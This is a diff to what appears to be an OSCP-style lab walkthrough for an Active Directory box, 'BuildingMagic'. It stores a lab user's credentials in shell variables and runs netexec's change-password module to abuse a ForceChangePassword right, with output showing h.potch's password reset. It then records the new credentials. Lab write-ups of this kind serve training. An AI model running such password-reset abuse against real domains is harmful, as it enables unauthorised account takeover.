@@ -75,9 +75,34 @@ r.haggard:rubeushagrid
 ```
 
 
+DOMAIN=BUILDINGMAGIC.LOCAL
+IP=10.1.219.178
+USER=r.haggard
+PASS=rubeushagrid
+
 ### ForceChangePassword
 
 ![](assets/Pasted%20image%2020261229114614.png)
+
+```
+==TUSER=h.potch== 
+                                                                                                                                                           
+┌──(kali㉿kali)-[~/git/oscp-walkthroughs/AD/BuildingMagic]
+└─$ **nxc smb "$IP" -u "$USER" -p "$PASS" -M change-password -o USER="$TUSER"** NEWPASS=NewPass123!
+/usr/lib/python3/dist-packages/lsassy/impacketfile.py:90: SyntaxWarning: 'return' in a 'finally' block
+  return True
+SMB         10.1.219.178    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:BUILDINGMAGIC.LOCAL) (signing:True) (SMBv1:None) (Null Auth:True)                                                                                                                                     
+SMB         10.1.219.178    445    DC01             [+] BUILDINGMAGIC.LOCAL\r.haggard:rubeushagrid 
+SMB         10.1.219.178    445    DC01             [-] Provided Neo4J credentials (neo4j:bloodhoundcommunityedition) are not valid.
+CHANGE-P... 10.1.219.178    445    DC01             [+] Successfully changed password for h.potch
+
+
+```
+
+DOMAIN=BUILDINGMAGIC.LOCAL
+IP=10.1.219.178
+USER=h.potch
+PASS=NewPass123!
 ## Initial Access 
 ## Privilege Escalation 
 ## Post Exploitation 
